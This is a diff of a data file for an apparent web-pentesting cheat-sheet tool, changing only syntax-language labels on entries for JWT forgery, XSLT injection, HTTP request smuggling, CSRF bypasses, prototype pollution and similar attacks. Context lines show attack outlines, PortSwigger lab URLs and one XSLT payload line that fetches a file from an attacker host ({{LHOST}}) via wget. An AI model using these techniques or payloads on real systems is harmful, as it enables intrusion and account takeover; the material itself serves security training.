@@ -6,7 +6,7 @@ usefullCommandList["web_techniques"] = [
             {
                 title: "JWT: JWK header injection (Auth bypass)",
                 explanation: "By injecting a malicious JWK header into a JWT, an attacker can bypass authentication mechanisms.",
-                language: markdown,
+                language: synt_markdown,
                 command: "JWT: JWK header injection (Auth bypass)",
                 command_variation: `##### REQUIREMENTS:
 - A JWT must be used for authentication and the server must accept JWK headers for key discovery without proper validation.
@@ -56,7 +56,7 @@ after the attacker captures a valid JWT, they can modify the JWK header to point
             {
                 title: "JWT: bypass via kid header path traversal (Auth bypass)",
                 explanation: "By exploiting a vulnerability in the handling of the 'kid' header in JWTs, an attacker can perform path traversal to point to a file containing a known key (e.g., /dev/null), allowing them to forge a valid token and bypass authentication.",
-                language: markdown,
+                language: synt_markdown,
                 command: "JWT: bypass via kid header path traversal (Auth bypass)",
                 command_variation: `##### REQUIREMENTS:
 - Burp Suite with the **JWT Editor** extension installed
@@ -121,7 +121,7 @@ Send the request to an authenticated administrative endpoint (e.g., \`/admin\`).
             {
                 title: "JWT: bypass via jku header injection (Auth bypass)",
                 explanation: "By injecting a malicious JKU (JWK Set URL) header into a JWT, an attacker can redirect the server to fetch the public key from an attacker-controlled server, allowing them to sign a forged token with their own key and bypass authentication.",
-                language: markdown,
+                language: synt_markdown,
                 command: "JWT: bypass via jku header injection (Auth bypass)",
                 command_variation: `##### REQUIREMENTS:
 - Burp Suite with the **JWT Editor** extension installed
@@ -210,7 +210,7 @@ verifies the signature successfully, and treats the request as administrator.
             {
                 title: "MASS ASSIGNMENT: abuse /api endpoint",
                 explanation: "By exploiting a mass assignment vulnerability in the /api endpoint, an attacker can manipulate the request payload to escalate privileges or bypass authorization checks, such as applying a 100% discount to a purchase.",
-                language: markdown,
+                language: synt_markdown,
                 command: "MASS ASSIGNMENT: abuse /api/checkout endpoint",
                 command_variation: `##### REQUIREMENTS:
 - crawl the host and manually click through all the flows
@@ -256,7 +256,7 @@ Run a crawler audit to map all endpoints. Also manually click through the happy 
             {
                 title: "'xslt-injection' attack",
                 explanation: "Use 'xslt-injection' to execute system commands, read files, write files and more",
-                language: bash,
+                language: synt_bash,
                 command: "xslt-injection",
                 command_variation: `##### REQUIREMENTS:
 # The application must utilize XSLT transformations on user-supplied input without proper validation or sanitization
@@ -327,7 +327,7 @@ os.system("wget http://{{LHOST}}/test-python")
             {
                 title: "'web cache poisoning' attack",
                 explanation: "Use 'web-cache poisoning' to inject code into the cache of a web application, which can then be served to other users, leading to widespread exploitation",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "web cache poisoning # checks",
                 command_variation: `##### REFERENCE:
 # https://portswigger.net/web-security/web-cache-poisoning
@@ -397,7 +397,7 @@ Additionally, check manually:
             {
                 title: "'Host-Header poisoning' attack",
                 explanation: "Use 'Host-Header poisoning' to manipulate the Host header in HTTP requests, which can lead to various attacks such as cache poisoning, password reset poisoning, and more",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "Host-Header poisoning # checks",
                 command_variation: `##### REFERENCE:
 https://portswigger.net/web-security/host-header
@@ -444,7 +444,7 @@ Connection state attacks exploit the fact that a reverse proxy/front-end only va
             {
                 title: "'HTTP request smuggling' attack",
                 explanation: "HTTP request smuggling is a technique for interfering with the way a web site processes sequences of HTTP requests that are received from one or more users.",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "HTTP request smuggling # detection, obfuscation & variations, http/ 1.1",
                 command_variation: `##### REFERENCE:
 https://portswigger.net/web-security/request-smuggling#what-is-http-request-smuggling
@@ -519,7 +519,7 @@ Transfer-Encoding
             {
                 title: "'HTTP request smuggling' attack - TE.TE > TE.CL",
                 explanation: "Use 'HTTP' request smuggling to exploit a TE.TE vulnerability",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "HTTP request smuggling # TE.TE exploitation, http/ 1.1",
                 command_variation: `##### REQUIREMENTS:
 - Front-end and back-end both support \`Transfer-Encoding\`, but one rejects obfuscated TE headers and falls back to \`Content-Length\`.
@@ -620,7 +620,7 @@ x=1\\r\\n
             {
                 title: "'HTTP request smuggling' attack - TE.CL",
                 explanation: "Use 'HTTP' request smuggling to exploit a TE.CL vulnerability",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "HTTP request smuggling # TE.CL exploitation, http/ 1.1",
                 command_variation: `##### REQUIREMENTS:
 - Front-end supports Transfer-encoding, while the backend supports the Content length.
@@ -700,7 +700,7 @@ x=1\\r\\n
             {
                 title: "'HTTP request smuggling' attack - CL.TE",
                 explanation: "Use 'HTTP' request smuggling to exploit a CL.TE vulnerability",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "HTTP request smuggling # CL.TE exploitation, http/ 1.1",
                 command_variation: `##### REQUIREMENTS:
 - Front-end supports Content-length, while the backend supports the Transfer-Encoding header.
@@ -791,7 +791,7 @@ csrf=uGfrPZyvcpaKbsKZRaTCWi9z90RWB5oH&postId=7&name=testbro&email=testbro%40test
             {
                 title: "'HTTP request smuggling' attack - H2.TE crlf",
                 explanation: "Use 'HTTP' request smuggling to exploit a H2.TE vulnerability",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "HTTP request smuggling # H2.TE - crlf - exploitation, http/ 2",
                 command_variation: `##### REQUIREMENTS:
 - Front-end supports HTTP/2 and downgrades to HTTP/1.1 when forwarding to the back-end.
@@ -895,7 +895,7 @@ search=sup
             {
                 title: "'HTTP request smuggling' attack - H2.TE (response queue poisoning)",
                 explanation: "Use 'HTTP' request smuggling to exploit a H2.TE - response queue poisoning - vulnerability",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "HTTP request smuggling # H2.TE - response queue poisoning - exploitation, http/ 2",
                 command_variation: `##### REQUIREMENTS:
 - Front-end supports HTTP/2 and downgrades to HTTP/1.1 when forwarding to the back-end.
@@ -990,7 +990,7 @@ After several iterations, one of the Intruder responses will contain a victims s
             {
                 title: "'Client-side prototype pollution' attack",
                 explanation: "Use 'Client-side prototype pollution' to achieve DOM-based XSS",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "Client-side prototype-pollution",
                 command_variation: `##### REQUIREMENTS:
 - Burp Suite with the **Autovader** extension installed
@@ -1025,7 +1025,7 @@ window.location = "https://0a5c00ab04f8a3f5831ad3d300c60089.web-security-academy
             {
                 title: "'Server-side prototype pollution' attack",
                 explanation: "Use 'Server-side prototype pollution' to achieve DOM-based XSS",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "Server-side prototype-pollution",
                 command_variation: `##### REQUIREMENTS:
 - BURP active scanner message: N/A:, check for POST/PUT requests with a JSON body
@@ -1110,7 +1110,7 @@ RESPONSE 2:
             // {
             //     title: "'<...>' attack",
             //     explanation: "Use '' to ...",
-            //     language: bash,
+            //     language: synt_bash,
             //     command: "",
             //     command_variation: `##### REQUIREMENTS:
             // <...>
@@ -1134,7 +1134,7 @@ RESPONSE 2:
             {
                 title: "Brute-forcing a 'stay-logged-in' cookie",
                 explanation: "Use 'Burpsuite' to bruteforce a 'stay-logged-in' cookie value",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "Bruteforce 'stay-logged-in' cookie",
                 command_variation: `##### REQUIREMENTS:
 - You are able to decode an existing "stay-logged-in" cookie
@@ -1167,7 +1167,7 @@ Log in with 'stay logged in' checked. This adds a \`stay-logged-in\` cookie - a 
             {
                 title: "Username enumeration attack",
                 explanation: "Use 'username enumeration' to determine valid usernames",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "Username enumeration",
                 command_variation: `##### REQUIREMENTS:
 - possibility to intercept a login request and send it to intruder
@@ -1230,7 +1230,7 @@ multiple techniques on how to detect a username enumeration vulnerability based 
             {
                 title: "Exploit 'logical flaws' within webapps",
                 explanation: "Abuse 'logical flaws' to escalate privileges or abuse functionalities",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "logical flaws exploitation",
                 command_variation: `##### REQUIREMENTS:
 - There is a logical flaw present in input validation
@@ -1285,7 +1285,7 @@ Exploit logical flaws in a web application
             {
                 title: "CSRF: detection & requirements",
                 explanation: "Use 'CSRF' to detect if an endpoint is vulnerable and understand the requirements for a successful attack",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "CSRF: detection & requirements",
                 command_variation: `##### REQUIREMENTS:
 - A relevant action.
@@ -1329,7 +1329,7 @@ email=wiener@normal-user.com
             {
                 title: "CSRF: Forced OAuth Profile Linking attack",
                 explanation: "Abuse a missing state parameter on the OAuth linking callback to CSRF the attackers social profile onto a victim account, then login-as-victim via social login.",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "CSRF: OAuth Profile Linking",
                 command_variation: `##### REQUIREMENTS:
 - Target app supports OAuth2 profile linking alongside classic login
@@ -1382,7 +1382,7 @@ Admin's authenticated browser loads the iframe and hits /oauth-linking?code=... 
             {
                 title: "CSRF: Broken referer validation",
                 explanation: "Abuse a weak referer validation to perform a CSRF attack",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "CSRF: Broken referer validation",
                 command_variation: `##### REQUIREMENTS:
 - error message: "Invalid referer header"
@@ -1430,7 +1430,7 @@ history.pushState('', '', '/?{{RHOST}}');
             {
                 title: "CSRF: Token and/or key bypass",
                 explanation: "Bypass CSRF tokens and/or keys restrictions to perform a CSRF attack",
-                language: "language-markdown",
+                language: synt_markdown,
                 command: "CSRF: Token and/or key bypass",
                 command_variation: `##### REQUIREMENTS:
 - error message: "Invalid referer header"
@@ -1510,7 +1510,7 @@ https://0af600e9048be5f98194987400c60042.web-security-academy.net/?search=test%0
             {
                 title: "CSRF: SameSite Strict bypass via sibling domain",
                 explanation: "Bypass SameSite Strict cookie restrictions to perform a CSRF attack via a sibling domain",
-                language: bash,
+                language: synt_bash,
                 command: "CSRF: SameSite Strict bypass via sibling domain",
                 command_variation: `##### REQUIREMENTS:
 - The session cookie has "SameSite: Strict" attribute set
@@ -1605,7 +1605,7 @@ document.location = "https://cms-0ae00051047205c680c1d613009f00eb.web-security-a
             {
                 title: "CSRF: SameSite Lax bypass via cookie refresh",
                 explanation: "Bypass SameSite Lax cookie restrictions to perform a CSRF attack via cookie refresh",
-                language: bash,
+                language: synt_bash,
                 command: "CSRF: SameSite Lax bypass via cookie refresh (oauth)",
                 command_variation: `##### REQUIREMENTS:
 - The session cookie does not have the "SameSite" attribute set
@@ -1701,7 +1701,7 @@ The default samesite of chrome will be "lax" after a 2-minute window. This windo
             {
                 title: "prepare SOAP request",
                 explanation: "try to build a SOAP request and send it to the server, to check if the server is vulnerable to SOAP-based attacks",
-                language: bash,
+                language: synt_bash,
                 command: "Prepare SOAP request",
                 command_variation: `# SOAP Service Exploitation via WSDL
 
